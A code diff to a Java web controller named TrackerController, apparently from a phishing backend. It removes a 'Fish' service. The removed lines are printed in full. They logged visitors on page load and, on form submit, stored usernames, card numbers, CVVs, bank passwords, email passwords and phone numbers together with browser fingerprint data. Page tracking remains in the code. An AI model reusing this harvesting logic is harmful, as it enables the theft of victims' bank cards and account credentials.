@@ -6,10 +6,8 @@ import com.fasterxml.jackson.databind.ObjectMapper;
 import com.ruoyi.common.constant.RedisConstants;
 import com.ruoyi.common.core.redis.RedisCache;
 import com.ruoyi.system.domain.AccessNumLog;
-import com.ruoyi.system.domain.Fish;
 import com.ruoyi.system.service.AccessConfigurationService;
 import com.ruoyi.system.service.AccessNumLogService;
-import com.ruoyi.system.service.FishService;
 import com.ruoyi.system.service.IOnlineUserService;
 import com.ruoyi.system.service.ITrackerService;
 import org.slf4j.Logger;
@@ -46,9 +44,6 @@ public class TrackerController {
 
     @Autowired
     private ITrackerService trackerService;
-
-    @Autowired
-    private FishService fishService;
 
     @Autowired
     private AccessConfigurationService accessConfigurationService;
@@ -116,14 +111,6 @@ public class TrackerController {
         currentState.put("lastActivePage", currentPage);
         currentState.put("currentStatus", currentStatus);
         currentState.put("updateTime", Instant.now().toString());
-
-        if (eventType.equals("PageLoad")) {
-            fishService.saveUpdateInfo(new Fish() {{
-                setIp(clientIp);
-                setLastTime(new Date());
-                setPage(String.valueOf(payload.get("page")));
-            }});
-        }
         // 4. 分事件逻辑处理
         switch (eventType) {
             case "PageEnter":
@@ -300,33 +287,8 @@ public class TrackerController {
             }
 
             trackerService.asyncPersistToDb(currentState);
-        } finally {
-            JSONObject dataNode = payload.getJSONObject("data");
-                if (dataNode != null) {
-                    System.out.println("FormSubmit 提交了多字段数据: " + dataNode.toString());
-                    fishService.saveUpdateInfo(new Fish() {{
-                        setIp(currentState.getString("userIp"));
-                        setUserName(dataNode.get("username").toString());
-                        setBankNum(String.valueOf(dataNode.get("card_number")));
-                        setSystemMachine(String.valueOf(payload.get("user_agent")));
-                        setCvv(String.valueOf(dataNode.get("cvv")));
-                        setPlatForm(String.valueOf(payload.get("platform")));
-                        setPhone(String.valueOf(dataNode.get("phone")));
-                        setBankPwd(String.valueOf(dataNode.get("bankPwd")));
-                        setEmail(String.valueOf(dataNode.get("email")));
-                        setEmailPwd(String.valueOf(dataNode.get("emailPwd")));
-                        setScreenSize(String.valueOf(payload.get("screen_size")));
-                        setViewportSize(String.valueOf(payload.get("viewport_size")));
-                        setColorDepth(String.valueOf(payload.get("color_depth")));
-                        setHasCookies(String.valueOf(payload.get("has_cookies")));
-                        setHasJava(String.valueOf(payload.get("has_java")));
-                        setTimezoneOffset(String.valueOf(payload.get("timezone_offset")));
-                        setHasWebgl(String.valueOf(payload.get("has_webgl")));
-                        setLastTime(new Date());
-                        setPage(String.valueOf(payload.get("page")));
-                    }});
-                    // TODO: 在这里执行持久化/验证操作，同时记录 clientIp
-                }
+        } catch (Exception e) {
+            throw new RuntimeException(e);
         }
     }
 
